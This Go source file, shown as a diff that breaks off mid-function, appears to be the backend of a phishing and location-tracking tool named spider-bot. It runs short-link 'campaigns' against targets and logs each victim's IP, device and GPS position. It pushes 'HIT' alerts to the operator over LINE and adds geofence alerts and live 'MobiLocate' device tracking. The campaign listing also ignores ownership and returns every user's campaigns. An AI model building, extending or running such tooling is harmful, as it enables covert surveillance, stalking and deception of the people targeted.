@@ -1,0 +1,1076 @@
+package services
+
+import (
+	"bytes"
+	"context"
+	"encoding/json"
+	"fmt"
+	"net/http"
+	"spider-bot/internal/utils"
+	"strconv"
+	"strings"
+	"time"
+
+	"spider-bot/internal/config"
+	"spider-bot/internal/database"
+
+	"github.com/google/uuid"
+	"github.com/redis/go-redis/v9"
+	"github.com/rs/zerolog/log"
+)
+
+// CampaignService handles phishing campaign operations
+type CampaignService struct {
+	cfg   *config.Config
+	redis *redis.Client
+	ctx   context.Context
+}
+
+func NewCampaignService(cfg *config.Config) *CampaignService {
+	return &CampaignService{
+		cfg:   cfg,
+		redis: database.Redis,
+		ctx:   context.Background(),
+	}
+}
+
+// NewCampaignServiceNil creates a CampaignService with nil config
+func NewCampaignServiceNil() *CampaignService {
+	return &CampaignService{
+		redis: database.Redis,
+		ctx:   context.Background(),
+	}
+}
+
+func (s *CampaignService) CreateCampaign(targetID, templateID, name, link, userID string) (*database.Campaign, error) {
+	campaignUUID := uuid.New()
+	shortCode := generateShortCode()
+	shortLink := fmt.Sprintf("/s/%s", shortCode)
+
+	targetUUID := uuid.MustParse(targetID)
+	userUUID := uuid.MustParse(userID)
+
+	// templateID can be a UUID or a slug — look up by slug if UUID parse fails
+	templateUUID, parseErr := uuid.Parse(templateID)
+	if parseErr != nil {
+		// Try slug lookup
+		var slugStr string
+		var ver int
+		rowErr := database.DB.QueryRow("SELECT slug, version FROM templates WHERE slug = ? AND status = 'active'", templateID).Scan(&slugStr, &ver)
+		if rowErr != nil {
+			return nil, fmt.Errorf("template not found: %s", templateID)
+		}
+		// Get the latest template ID for this slug+version
+		idRowErr := database.DB.QueryRow("SELECT id FROM templates WHERE slug = ? AND version = ?", slugStr, ver).Scan(&templateID)
+		if idRowErr != nil {
+			return nil, fmt.Errorf("template lookup failed: %s", templateID)
+		}
+		templateUUID, _ = uuid.Parse(templateID)
+	}
+
+	campaign := &database.Campaign{
+		ID:         campaignUUID,
+		TargetID:   targetUUID,
+		TemplateID: templateUUID,
+		Name:       name,
+		Link:       link,
+		ShortLink:  shortLink,
+		UserID:     userUUID,
+		Status:     "active",
+		Permission: "gps",
+		MaxClicks:  0,
+		CreatedAt:  time.Now(),
+		UpdatedAt:  time.Now(),
+	}
+
+	_, err := database.DB.Exec(
+		`INSERT INTO campaigns (id, target_id, template_id, name, link, short_link, user_id,
+		 status, permissions, max_clicks, created_at, updated_at)
+		 VALUES (?, ?, ?, ?, ?, ?, ?, 'active', 'gps', 0, CURRENT_TIMESTAMP, CURRENT_TIMESTAMP)`,
+		campaignUUID.String(), targetUUID.String(), templateUUID.String(),
+		name, link, shortLink, userUUID.String())
+	if err != nil {
+		return nil, err
+	}
+
+	return campaign, nil
+}
+
+func (s *CampaignService) GetCampaign(id string) (*database.Campaign, error) {
+	var idStr, targetIDStr, templateIDStr, name, link, shortLink, status, userIdStr, permission, abTestGroup string
+	var msgStr *string
+	var scheduledAtStr, expiresAtStr *string
+	var maxClicksStr, clickCountStr string
+
+	var createdAtStr, updatedAtStr string
+	row := database.DB.QueryRow("SELECT id, target_id, template_id, name, COALESCE(message,'') || '', link, short_link, "+
+		"status, COALESCE(scheduled_at,'') || '', COALESCE(expires_at,'') || '', "+
+		"COALESCE(max_clicks,0) || '', COALESCE(click_count,0) || '', permissions, "+
+		"user_id, COALESCE(a_b_test_group,'') || '', created_at, updated_at "+
+		"FROM campaigns WHERE id = ?", id)
+	err := row.Scan(
+		&idStr, &targetIDStr, &templateIDStr, &name, &msgStr, &link, &shortLink,
+		&status, &scheduledAtStr, &expiresAtStr, &maxClicksStr, &clickCountStr,
+		&permission, &userIdStr, &abTestGroup, &createdAtStr, &updatedAtStr,
+	)
+	if err != nil {
+		log.Printf("[GetCampaign] error id=%s err=%v", id, err)
+		return nil, err
+	}
+
+	// Trim whitespace from all string variables (SQLite TEXT storage)
+	idStr = strings.TrimSpace(idStr)
+	targetIDStr = strings.TrimSpace(targetIDStr)
+	templateIDStr = strings.TrimSpace(templateIDStr)
+	name = strings.TrimSpace(name)
+	link = strings.TrimSpace(link)
+	shortLink = strings.TrimSpace(shortLink)
+	status = strings.TrimSpace(status)
+	permission = strings.TrimSpace(permission)
+	userIdStr = strings.TrimSpace(userIdStr)
+	createdAtStr = strings.TrimSpace(createdAtStr)
+	updatedAtStr = strings.TrimSpace(updatedAtStr)
+
+	var maxClicks, clickCount int
+	fmt.Sscanf(maxClicksStr, "%d", &maxClicks)
+	fmt.Sscanf(clickCountStr, "%d", &clickCount)
+
+	var c database.Campaign
+	if uid, e := uuid.Parse(idStr); e == nil {
+		c.ID = uid
+	}
+	if tid, e := uuid.Parse(targetIDStr); e == nil {
+		c.TargetID = tid
+	}
+	if tid2, e := uuid.Parse(templateIDStr); e == nil {
+		c.TemplateID = tid2
+	}
+	c.Name = name
+	c.Message = msgStr
+	c.Link = link
+	c.ShortLink = shortLink
+	c.Status = status
+	c.Permission = permission
+	c.MaxClicks = maxClicks
+	c.ClickCount = clickCount
+	if uid2, e := uuid.Parse(userIdStr); e == nil {
+		c.UserID = uid2
+	}
+	if abTestGroup != "" {
+		c.ABTestGroup = &abTestGroup
+	}
+
+	if t, e := time.Parse(time.RFC3339, createdAtStr); e == nil {
+		c.CreatedAt = t
+	} else if t2, e2 := time.Parse("2006-01-02 15:04:05", createdAtStr); e2 == nil {
+		c.CreatedAt = t2
+	}
+	if t, e := time.Parse(time.RFC3339, updatedAtStr); e == nil {
+		c.UpdatedAt = t
+	} else if t2, e2 := time.Parse("2006-01-02 15:04:05", updatedAtStr); e2 == nil {
+		c.UpdatedAt = t2
+	}
+
+	if scheduledAtStr != nil {
+		if t, e := time.Parse(time.RFC3339, *scheduledAtStr); e == nil {
+			c.ScheduledAt = &t
+		} else if t2, e2 := time.Parse("2006-01-02 15:04:05", *scheduledAtStr); e2 == nil {
+			c.ScheduledAt = &t2
+		}
+	}
+	if expiresAtStr != nil {
+		if t, e := time.Parse(time.RFC3339, *expiresAtStr); e == nil {
+			c.ExpiresAt = &t
+		} else if t2, e2 := time.Parse("2006-01-02 15:04:05", *expiresAtStr); e2 == nil {
+			c.ExpiresAt = &t2
+		}
+	}
+
+	return &c, nil
+}
+
+func (s *CampaignService) ListCampaigns(userID string, page, perPage int) ([]database.Campaign, int, error) {
+	offset := (page - 1) * perPage
+
+	campaigns := make([]database.Campaign, 0)
+	// Show all campaigns (legacy campaigns may have various user_ids)
+	rows, err := database.DB.Query(
+		"SELECT id, target_id, template_id, name, message, link, short_link, " +
+			"status, scheduled_at, expires_at, max_clicks, click_count, permissions, " +
+			"user_id, a_b_test_group, created_at, updated_at " +
+			"FROM campaigns " +
+			"ORDER BY created_at DESC LIMIT " + fmt.Sprint(perPage) + " OFFSET " + fmt.Sprint(offset))
+	if err != nil {
+		return nil, 0, err
+	}
+	defer rows.Close()
+
+	for rows.Next() {
+		var idStr, targetIDStr, templateIDStr, name, link, shortLink, status, permission, userIdStr string
+		var msg, scheduledAtStr, expiresAtStr, abGroup *string
+		var maxClicks, clickCount int
+		var createdAtStr, updatedAtStr string
+
+		if err := rows.Scan(
+			&idStr,
+			&targetIDStr, &templateIDStr, &name,
+			&msg, &link, &shortLink, &status,
+			&scheduledAtStr, &expiresAtStr, &maxClicks,
+			&clickCount, &permission, &userIdStr,
+			&abGroup, &createdAtStr, &updatedAtStr,
+		); err != nil {
+			continue
+		}
+
+		var c database.Campaign
+		if uid, e := uuid.Parse(idStr); e == nil {
+			c.ID = uid
+		}
+		if tid, e := uuid.Parse(targetIDStr); e == nil {
+			c.TargetID = tid
+		}
+		if tid2, e := uuid.Parse(templateIDStr); e == nil {
+			c.TemplateID = tid2
+		}
+		c.Name = name
+		c.Message = msg
+		c.Link = link
+		c.ShortLink = shortLink
+		c.Status = status
+		c.MaxClicks = maxClicks
+		c.ClickCount = clickCount
+		c.Permission = permission
+		if uid2, e := uuid.Parse(userIdStr); e == nil {
+			c.UserID = uid2
+		}
+		c.ABTestGroup = abGroup
+		if t, e := time.Parse(time.RFC3339, createdAtStr); e == nil {
+			c.CreatedAt = t
+		} else if t2, e2 := time.Parse("2006-01-02 15:04:05", createdAtStr); e2 == nil {
+			c.CreatedAt = t2
+		}
+		if t, e := time.Parse(time.RFC3339, updatedAtStr); e == nil {
+			c.UpdatedAt = t
+		} else if t2, e2 := time.Parse("2006-01-02 15:04:05", updatedAtStr); e2 == nil {
+			c.UpdatedAt = t2
+		}
+		if msg != nil {
+			c.Message = msg
+		}
+		if scheduledAtStr != nil {
+			if t, e := time.Parse(time.RFC3339, *scheduledAtStr); e == nil {
+				c.ScheduledAt = &t
+			} else if t2, e2 := time.Parse("2006-01-02 15:04:05", *scheduledAtStr); e2 == nil {
+				c.ScheduledAt = &t2
+			}
+		}
+		if expiresAtStr != nil {
+			if t, e := time.Parse(time.RFC3339, *expiresAtStr); e == nil {
+				c.ExpiresAt = &t
+			} else if t2, e2 := time.Parse("2006-01-02 15:04:05", *expiresAtStr); e2 == nil {
+				c.ExpiresAt = &t2
+			}
+		}
+
+		campaigns = append(campaigns, c)
+	}
+
+	var total int
+	database.DB.QueryRow(
+		"SELECT COUNT(*) FROM campaigns").Scan(&total)
+
+	return campaigns, total, nil
+}
+
+func (s *CampaignService) UpdateCampaign(id, name, status, userID string) error {
+	_, err := database.DB.Exec(
+		"UPDATE campaigns SET name = ?, status = ?, updated_at = CURRENT_TIMESTAMP WHERE id = ? AND user_id = ?",
+		name, status, id, userID)
+	return err
+}
+
+func (s *CampaignService) DeleteCampaign(id, userID string) error {
+	_, err := database.DB.Exec(
+		"DELETE FROM campaigns WHERE id = ? AND user_id = ?", id, userID)
+	return err
+}
+
+func (s *CampaignService) IncrementClickCount(shortCode string) {
+	_, err := database.DB.Exec(
+		"UPDATE campaigns SET click_count = click_count + 1 WHERE short_link = ?", "/s/"+shortCode)
+	if err != nil {
+		log.Warn().Err(err).Msg("Failed to increment click count")
+	}
+}
+
+func (s *CampaignService) RecordData(campaignID, ipAddr string, data map[string]interface{}) error {
+	deviceType := "unknown"
+	if dt, ok := data["device_type"]; ok {
+		if s, ok := dt.(string); ok {
+			deviceType = s
+		}
+	}
+	browser := "unknown"
+	if b, ok := data["browser"]; ok {
+		if s, ok := b.(string); ok {
+			browser = s
+		}
+	}
+	os := "unknown"
+	if o, ok := data["os"]; ok {
+		if s, ok := o.(string); ok {
+			os = s
+		}
+	}
+
+	deviceInfo := "{}"
+	if di, ok := data["device_info"]; ok {
+		if d, ok := di.(string); ok {
+			deviceInfo = d
+		}
+	} else {
+		deviceInfo = fmt.Sprintf(`{"type":"%s","browser":"%s","os":"%s"}`, deviceType, browser, os)
+	}
+	userAgent := ""
+	if ua, ok := data["user_agent"]; ok {
+		userAgent = fmt.Sprintf("%s", ua)
+	}
+	gpsData := "{}"
+	if g, ok := data["gps_data"]; ok {
+		if gs, ok := g.(string); ok {
+			gpsData = gs
+		}
+	}
+	location := "{}"
+	if l, ok := data["location"]; ok {
+		if ls, ok := l.(string); ok {
+			location = ls
+		}
+	}
+
+	query := `INSERT INTO data_records (campaign_id, ip_address, user_agent, device_info, gps_data, location, created_at)
+		VALUES (?, ?, ?, ?, ?, ?, CURRENT_TIMESTAMP)`
+
+	_, err := database.DB.Exec(query, campaignID, ipAddr, userAgent, deviceInfo, gpsData, location)
+	if err != nil {
+		log.Error().Err(err).Str("campaign_id", campaignID).Msg("Failed to record data")
+		// Store in Redis as fallback
+		key := fmt.Sprintf("data:pending:%s", campaignID)
+		data["ip_address"] = ipAddr
+		data["campaign_id"] = campaignID
+		data["created_at"] = time.Now().Unix()
+		if database.Redis != nil {
+			database.Redis.RPush(database.Ctx, key, data).Err()
+		}
+		return err
+	}
+
+	log.Info().Str("campaign_id", campaignID).Str("ip", ipAddr).Msg("Data recorded")
+	return nil
+}
+
+// DomainService handles domain rotation
+type QueueService struct {
+	cfg   *config.Config
+	redis *redis.Client
+	ctx   context.Context
+}
+
+func NewQueueService(cfg *config.Config) *QueueService {
+	return &QueueService{
+		cfg:   cfg,
+		redis: database.Redis,
+		ctx:   context.Background(),
+	}
+}
+
+func (s *QueueService) EnqueueJob(jobType string, payload map[string]interface{}) error {
+	job := map[string]interface{}{
+		"type":    jobType,
+		"payload": payload,
+		"created": time.Now().Unix(),
+	}
+	return s.redis.LPush(database.Ctx, "job_queue", job).Err()
+}
+
+func (s *QueueService) ProcessQueue() {
+	// Process jobs from queue
+	// This runs in a goroutine
+	for {
+		_, err := s.redis.BRPop(database.Ctx, 5*time.Second, "job_queue").Result()
+		if err != nil {
+			continue
+		}
+
+		// Parse and process job
+		// ...
+	}
+}
+
+// NotificationService handles LINE/Telegram notifications
+type NotificationService struct {
+	cfg *config.Config
+	ctx context.Context
+}
+
+func NewNotificationService(cfg *config.Config) *NotificationService {
+	return &NotificationService{cfg: cfg, ctx: context.Background()}
+}
+
+// NotifyCampaignHit is called when a campaign gets a HIT (data capture)
+// It looks up the campaign owner's LINE ID and sends a notification
+func (s *NotificationService) NotifyCampaignHit(campaignID, ipAddr, deviceType, gpsData string) {
+	// Build WebSocket payload
+	payload := map[string]interface{}{
+		"type":        "data_received",
+		"campaign_id": campaignID,
+		"ip_address":  ipAddr,
+		"device_type": deviceType,
+		"gps_data":    gpsData,
+		"timestamp":   time.Now().Unix(),
+	}
+
+	// Broadcast via WebSocket (skip if Redis unavailable)
+	if database.Redis != nil {
+		data, _ := json.Marshal(payload)
+		database.Redis.Publish(database.Ctx, "ws:updates", string(data)).Err()
+	}
+
+	// Look up campaign owner and send LINE notification
+	go s.sendHitToOwner(campaignID, ipAddr, deviceType, gpsData)
+}
+
+// sendHitToOwner looks up the campaign owner's LINE ID and sends notification
+func (s *NotificationService) sendHitToOwner(campaignID, ipAddr, deviceType, gpsData string) {
+	if s.cfg == nil || s.cfg.LINEAccessToken == "" {
+		log.Warn().Str("campaign", campaignID).Msg("LINE access token not configured, skipping notification")
+		return
+	}
+
+	// Step 1: Get campaign owner's user_id
+	var userID string
+	err := database.DB.QueryRow("SELECT user_id FROM campaigns WHERE id = ?", campaignID).Scan(&userID)
+	if err != nil {
+		log.Error().Err(err).Str("campaign", campaignID).Msg("Failed to get campaign owner")
+		return
+	}
+
+	// Step 2: Get user's LINE ID
+	var lineID string
+	err = database.DB.QueryRow("SELECT line_id FROM users WHERE id = ?", userID).Scan(&lineID)
+	if err != nil || lineID == "" {
+		log.Debug().Str("user", userID).Msg("User has no LINE ID configured")
+		return
+	}
+
+	// Step 3: Build notification message
+	message := s.buildHitMessage(campaignID, ipAddr, deviceType, gpsData)
+
+	// Step 4: Send LINE message
+	err = s.sendLINEPush(lineID, message)
+	if err != nil {
+		log.Error().Err(err).Str("campaign", campaignID).Str("line_user", lineID).Msg("Failed to send LINE notification")
+	} else {
+		log.Info().Str("campaign", campaignID).Str("line_user", lineID).Msg("LINE notification sent")
+	}
+}
+
+// buildHitMessage creates a formatted HIT notification for LINE
+func (s *NotificationService) buildHitMessage(campaignID, ipAddr, deviceType, gpsData string) string {
+	// Get campaign name
+	campaignName := "Unknown Campaign"
+	var nameStr string
+	err := database.DB.QueryRow("SELECT name FROM campaigns WHERE id = ?", campaignID).Scan(&nameStr)
+	if err == nil && nameStr != "" {
+		campaignName = nameStr
+	}
+
+	// Parse GPS data
+	lat, lng, accuracy := "N/A", "N/A", "N/A"
+	if gpsData != "{}" && gpsData != "" {
+		var gpsMap map[string]interface{}
+		if json.Unmarshal([]byte(gpsData), &gpsMap) == nil {
+			if v, ok := gpsMap["lat"]; ok {
+				lat = fmt.Sprintf("%v", v)
+			}
+			if v, ok := gpsMap["lng"]; ok {
+				lng = fmt.Sprintf("%v", v)
+			}
+			if v, ok := gpsMap["accuracy"]; ok {
+				accuracy = fmt.Sprintf("%v", v)
+			}
+		}
+	}
+
+	// Get device details from data_records
+	browser, osStr := "N/A", "N/A"
+	var deviceInfoStr string
+	if err := database.DB.QueryRow(
+		"SELECT COALESCE(device_info, '') FROM data_records WHERE campaign_id = ? ORDER BY created_at DESC LIMIT 1",
+		campaignID).Scan(&deviceInfoStr); err == nil && deviceInfoStr != "" && deviceInfoStr != "{}" {
+		var devMap map[string]interface{}
+		if json.Unmarshal([]byte(deviceInfoStr), &devMap) == nil {
+			if v, ok := devMap["browser"]; ok {
+				browser = fmt.Sprintf("%v", v)
+			}
+			if v, ok := devMap["os"]; ok {
+				osStr = fmt.Sprintf("%v", v)
+			}
+		}
+	}
+
+	// Get user_agent for more info
+	var userAgentStr string
+	database.DB.QueryRow(
+		"SELECT COALESCE(user_agent, '') FROM data_records WHERE campaign_id = ? ORDER BY created_at DESC LIMIT 1",
+		campaignID).Scan(&userAgentStr)
+
+	timestamp := time.Now().Format("2006-01-02 15:04:05")
+
+	message := fmt.Sprintf(
+		"🎣 HIT: %s\n\n"+
+			"📱 อุปกรณ์: %s / %s\n"+
+			"🌐 IP: %s\n"+
+			"📍 GPS: %s, %s (±%s ม.)\n"+
+			"⏰ เวลา: %s",
+		campaignName,
+		osStr, browser,
+		ipAddr, lat, lng, accuracy,
+		timestamp,
+	)
+
+	// Add user agent info if available
+	if userAgentStr != "" && userAgentStr != "unknown" {
+		message += fmt.Sprintf("\n🔗 User-Agent: %s", userAgentStr)
+	}
+
+	return message
+}
+
+// SendCampaignHitNotification sends a notification for a specific campaign HIT
+// Can be called directly with all details (e.g., from campaign handler)
+func (s *NotificationService) SendCampaignHitNotification(lineUserID, campaignName, ipAddr, device, os, lat, lng, accuracy string) error {
+	message := fmt.Sprintf(
+		"🎣 HIT: %s\n\n"+
+			"📱 อุปกรณ์: %s / %s\n"+
+			"🌐 IP: %s\n"+
+			"📍 GPS: %s, %s (±%s ม.)\n"+
+			"⏰ เวลา: %s",
+		campaignName, os, device,
+		ipAddr, lat, lng, accuracy,
+		time.Now().Format("2006-01-02 15:04:05"),
+	)
+
+	return s.sendLINEPush(lineUserID, message)
+}
+
+// SendGeofenceAlert sends a geofence entry/exit alert via LINE
+func (s *NotificationService) SendGeofenceAlert(lineUserID, sessionName, geofenceName, alertType, lat, lng, distanceStr string) error {
+	emoji := "🟢"
+	if alertType == "exit" {
+		emoji = "🔴"
+	}
+
+	message := fmt.Sprintf(
+		"%s แจ้งเตือนเขตภูมิศาสตร์\n\n"+
+			"📱 อุปกรณ์: %s\n"+
+			"📍 เขต: %s\n"+
+			"⚡ สถานะ: %s\n"+
+			"📍 พิกัด: %s, %s\n"+
+			"📏 ระยะจากศูนย์: %s ม.\n"+
+			"⏰ เวลา: %s",
+		emoji, sessionName, geofenceName,
+		map[string]string{"enter": "เข้าเขต", "exit": "ออกเขต"}[alertType],
+		lat, lng, distanceStr,
+		time.Now().Format("2006-01-02 15:04:05"),
+	)
+
+	return s.sendLINEPush(lineUserID, message)
+}
+
+// SendMobiLocateStatus sends MobiLocate session status update
+func (s *NotificationService) SendMobiLocateStatus(lineUserID, deviceName, status string) error {
+	statusText := map[string]string{
+		"connecting":   "กำลังเชื่อมต่อ...",
+		"connected":    "เชื่อมต่อสำเร็จ",
+		"tracking":     "ติดตามตำแหน่ง",
+		"paused":       "หยุดชั่วคราว",
+		"disconnected": "ตัดการเชื่อมต่อ",
+	}
+	st := statusText[status]
+	if st == "" {
+		st = status
+	}
+
+	message := fmt.Sprintf(
+		"📱 MobiLocate Status\n\n"+
+			"อุปกรณ์: %s\n"+
+			"สถานะ: %s\n"+
+			"เวลา: %s",
+		deviceName, st, time.Now().Format("2006-01-02 15:04:05"),
+	)
+
+	return s.sendLINEPush(lineUserID, message)
+}
+
+// SendCampaignReport sends a campaign summary report
+func (s *NotificationService) SendCampaignReport(lineUserID, campaignName, totalClicks, totalData, totalPixels string) error {
+	message := fmt.Sprintf(
+		"📊 สรุปแคมเปญ: %s\n\n"+
+			"🖱️ คลิกทั้งหมด: %s\n"+
+			"📊 เก็บข้อมูล: %s รายการ\n"+
+			"🖼️ Pixel โหลด: %s ครั้ง\n"+
+			"📅 อัปเดต: %s",
+		campaignName, totalClicks, totalData, totalPixels,
+		time.Now().Format("2006-01-02 15:04:05"),
+	)
+
+	return s.sendLINEPush(lineUserID, message)
+}
+
+// sendLINEPush sends a push message to a LINE user via LINE Messaging API
+func (s *NotificationService) sendLINEPush(userID, message string) error {
+	if s.cfg == nil || s.cfg.LINEAccessToken == "" {
+		log.Warn().Msg("LINE access token not configured")
+		return fmt.Errorf("LINE access token not configured")
+	}
+
+	url := "https://api.line.me/v2/bot/message/push"
+
+	payload := map[string]interface{}{
+		"to": userID,
+		"messages": []map[string]interface{}{
+			{
+				"type": "text",
+				"text": message,
+			},
+		},
+	}
+
+	data, err := json.Marshal(payload)
+	if err != nil {
+		log.Error().Err(err).Msg("Failed to marshal LINE payload")
+		return fmt.Errorf("failed to marshal payload: %w", err)
+	}
+
+	req, err := http.NewRequest("POST", url, bytes.NewBuffer(data))
+	if err != nil {
+		log.Error().Err(err).Msg("Failed to create LINE request")
+		return fmt.Errorf("failed to create request: %w", err)
+	}
+
+	req.Header.Set("Content-Type", "application/json")
+	req.Header.Set("Authorization", "Bearer "+s.cfg.LINEAccessToken)
+
+	client := &http.Client{Timeout: 10 * time.Second}
+	resp, err := client.Do(req)
+	if err != nil {
+		log.Error().Err(err).Str("user_id", userID).Msg("LINE request failed")
+		return fmt.Errorf("request failed: %w", err)
+	}
+	defer resp.Body.Close()
+
+	if resp.StatusCode >= 400 {
+		// Read error response for debugging
+		errResp := make(map[string]interface{})
+		json.NewDecoder(resp.Body).Decode(&errResp)
+		log.Error().
+			Int("status", resp.StatusCode).
+			Any("error_response", errResp).
+			Str("user_id", userID).
+			Msg("LINE API error")
+		return fmt.Errorf("LINE API error: status=%d", resp.StatusCode)
+	}
+
+	log.Info().Str("user_id", userID).Msg("LINE push message sent successfully")
+	return nil
+}
+
+// sendLINEMessage kept for backward compatibility (deprecated — use sendLINEPush)
+func (s *NotificationService) sendLINEMessage(userID, message string) error {
+	return s.sendLINEPush(userID, message)
+}
+
+// SendHitNotification kept for backward compatibility
+func (s *NotificationService) SendHitNotification(lineUserID, campaignName, ipAddr, device, lat, lng string) error {
+	return s.SendCampaignHitNotification(lineUserID, campaignName, ipAddr, device, "unknown", lat, lng, "0")
+}
+
+// SendGPSCoordination kept for backward compatibility
+func (s *NotificationService) SendGPSCoordination(lineUserID, campaignName, lat, lng, accuracy string) error {
+	return s.SendCampaignHitNotification(lineUserID, campaignName, "N/A", "N/A", "GPS", lat, lng, accuracy)
+}
+
+// TemplateService handles template CRUD operations
+type TemplateService struct {
+	ctx context.Context
+}
+
+func NewTemplateService() *TemplateService {
+	return &TemplateService{ctx: context.Background()}
+}
+
+func (s *TemplateService) CreateTemplate(name, slug, category, subcategory, description, htmlBody, ogTitle, ogDescription, ogImageURL, redirectURL, permissions, templateType, previewURL, userID string) (*database.Template, error) {
+	templateUUID := uuid.New()
+	template := &database.Template{
+		ID:            templateUUID,
+		Name:          name,
+		Slug:          slug,
+		Category:      category,
+		Subcategory:   utils.StringPtr(subcategory),
+		Description:   utils.StringPtr(description),
+		HTMLBody:      htmlBody,
+		OGTitle:       utils.StringPtr(ogTitle),
+		OGDescription: utils.StringPtr(ogDescription),
+		OGImageURL:    utils.StringPtr(ogImageURL),
+		RedirectURL:   utils.StringPtr(redirectURL),
+		Permissions:   permissions,
+		TemplateType:  templateType,
+		PreviewURL:    utils.StringPtr(previewURL),
+		Status:        "active",
+		Version:       1,
+		UserID:        uuid.MustParse(userID),
+		CreatedAt:     time.Now(),
+		UpdatedAt:     time.Now(),
+	}
+
+	_, err := database.DB.Exec(
+		`INSERT INTO templates (id, name, slug, category, subcategory, description, html_body, head_tags,
+		 og_title, og_description, og_image_url, redirect_url, permissions, template_type,
+		 preview_url, status, version, user_id, created_at, updated_at)
+		 VALUES (?, ?, ?, ?, ?, ?, ?, '{{.}}', ?, ?, ?, ?, ?, ?, ?, 'active', 1, ?, CURRENT_TIMESTAMP, CURRENT_TIMESTAMP)`,
+		templateUUID.String(), name, slug, category, subcategory, description, htmlBody,
+		ogTitle, ogDescription, ogImageURL, redirectURL, permissions, templateType,
+		previewURL, uuid.MustParse(userID).String())
+	if err != nil {
+		return nil, err
+	}
+
+	return template, nil
+}
+
+func (s *TemplateService) GetTemplateBySlug(slug string) (*database.Template, error) {
+	var template database.Template
+	var idStr, nameStr, slugStr, categoryStr string
+	var statusStr, versionStr string
+	var createdAtStr, updatedAtStr string
+	var subCat, desc, headTags, ogTitle, ogDesc, ogImg, redirectURL, previewURL *string
+	var permissionsStr, templateTypeStr, userIdStr string
+
+	err := database.DB.QueryRow(
+		"SELECT id, name, slug, category, subcategory, description, html_body, "+
+			"head_tags, og_title, og_description, og_image_url, redirect_url, "+
+			"permissions, template_type, preview_url, status, version, user_id, "+
+			"created_at, updated_at "+
+			"FROM templates WHERE slug = ? AND status = 'active'",
+		slug,
+	).Scan(
+		&idStr, &nameStr, &slugStr, &categoryStr,
+		&subCat, &desc, &template.HTMLBody,
+		&headTags, &ogTitle, &ogDesc,
+		&ogImg, &redirectURL, &permissionsStr,
+		&templateTypeStr, &previewURL, &statusStr,
+		&versionStr, &userIdStr, &createdAtStr, &updatedAtStr,
+	)
+	if err != nil {
+		return nil, err
+	}
+
+	template.ID, _ = uuid.Parse(idStr)
+	template.Name = nameStr
+	template.Slug = slugStr
+	template.Category = categoryStr
+	template.Subcategory = subCat
+	template.Description = desc
+	template.HeadTags = headTags
+	template.OGTitle = ogTitle
+	template.OGDescription = ogDesc
+	template.OGImageURL = ogImg
+	template.RedirectURL = redirectURL
+	template.Permissions = permissionsStr
+	template.TemplateType = templateTypeStr
+	template.PreviewURL = previewURL
+	template.Status = statusStr
+	template.Version, _ = strconv.Atoi(versionStr)
+	template.UserID, _ = uuid.Parse(userIdStr)
+
+	if t, e := time.Parse(time.RFC3339, createdAtStr); e == nil {
+		template.CreatedAt = t
+	} else if t2, e2 := time.Parse("2006-01-02 15:04:05", createdAtStr); e2 == nil {
+		template.CreatedAt = t2
+	}
+	if t, e := time.Parse(time.RFC3339, updatedAtStr); e == nil {
+		template.UpdatedAt = t
+	} else if t2, e2 := time.Parse("2006-01-02 15:04:05", updatedAtStr); e2 == nil {
+		template.UpdatedAt = t2
+	}
+
+	return &template, nil
+}
+
+func (s *TemplateService) UpdateTemplateVersion(templateID, htmlBody, changes, userID string) error {
+	// Get current template
+	var current database.Template
+	err := database.DB.QueryRow(
+		"SELECT version, html_body FROM templates WHERE id = ?", templateID).Scan(&current.Version, &current.HTMLBody)
+	if err != nil {
+		return err
+	}
+
+	// Save current version
+	_, err = database.DB.Exec(
+		`INSERT INTO template_versions (template_id, version, html_body, changes, created_by)
+		 VALUES (?, ?, ?, ?, ?)`,
+		templateID, current.Version, current.HTMLBody, changes, userID)
+	if err != nil {
+		return err
+	}
+
+	// Update template
+	_, err = database.DB.Exec(
+		"UPDATE templates SET html_body = ?, version = version + 1, updated_at = CURRENT_TIMESTAMP WHERE id = ?",
+		htmlBody, templateID)
+	return err
+}
+
+// MobiLocateService handles MobiLocate session management
+type MobiLocateService struct {
+	ctx         context.Context
+	redisClient *redis.Client
+}
+
+func NewMobiLocateService() *MobiLocateService {
+	return &MobiLocateService{
+		ctx:         context.Background(),
+		redisClient: database.Redis,
+	}
+}
+
+func (s *MobiLocateService) CreateSession(targetID, deviceID, deviceName, deviceModel, userID string) (*database.MobiLocateSession, error) {
+	sessionUUID := uuid.New()
+	targetUUID := stringToUUID(targetID)
+	session := &database.MobiLocateSession{
+		ID:          sessionUUID,
+		TargetID:    &targetUUID,
+		DeviceID:    &deviceID,
+		DeviceName:  &deviceName,
+		DeviceModel: &deviceModel,
+		UserID:      uuid.MustParse(userID),
+		Status:      "connecting",
+		CreatedAt:   time.Now(),
+		UpdatedAt:   time.Now(),
+	}
+
+	// Try to parse os_version from device model (basic extraction)
+	osVer := ""
+	if deviceModel != "" {
+		osVer = "Android"
+	}
+
+	_, err := database.DB.Exec(
+		`INSERT INTO mobilocate_sessions (id, target_id, device_id, device_name, device_model, os_version,
+		 status, battery_level, session_started, user_id, created_at, updated_at)
+		 VALUES (?, ?, ?, ?, ?, ?, 'connecting', 0, CURRENT_TIMESTAMP, ?, CURRENT_TIMESTAMP, CURRENT_TIMESTAMP)`,
+		sessionUUID.String(), targetUUID.String(), deviceID, deviceName, deviceModel, osVer,
+		uuid.MustParse(userID).String())
+	if err != nil {
+		return nil, err
+	}
+
+	return session, nil
+}
+
+func (s *MobiLocateService) UpdatePosition(sessionID, lat, lng, accuracy string) error {
+	if database.Redis == nil {
+		return nil
+	}
+	return database.Redis.HSet(s.ctx,
+		fmt.Sprintf("mobilocate:position:%s", sessionID),
+		map[string]interface{}{
+			"lat":      lat,
+			"lng":      lng,
+			"accuracy": accuracy,
+			"time":     time.Now().Unix(),
+		},
+	).Err()
+}
+
+func (s *MobiLocateService) GetPosition(sessionID string) (map[string]interface{}, error) {
+	result := make(map[string]interface{})
+
+	// In SQLite/local mode, Redis is nil — query DB directly
+	if s.redisClient == nil {
+		var lat, lng, accuracy, altitude, speed, heading float64
+		var source, timestampStr string
+		err := database.DB.QueryRow(
+			"SELECT latitude, longitude, accuracy, altitude, speed, heading, source, "+
+				"timestamp FROM location_history WHERE session_id = ? ORDER BY timestamp DESC LIMIT 1",
+			sessionID).Scan(
+			&lat, &lng, &accuracy, &altitude, &speed, &heading, &source, &timestampStr)
+		if err != nil {
+			return result, err
+		}
+		result["latitude"] = lat
+		result["longitude"] = lng
+		result["accuracy"] = accuracy
+		result["altitude"] = altitude
+		result["speed"] = speed
+		result["heading"] = heading
+		result["source"] = source
+		result["timestamp"] = timestampStr
+		return result, nil
+	}
+
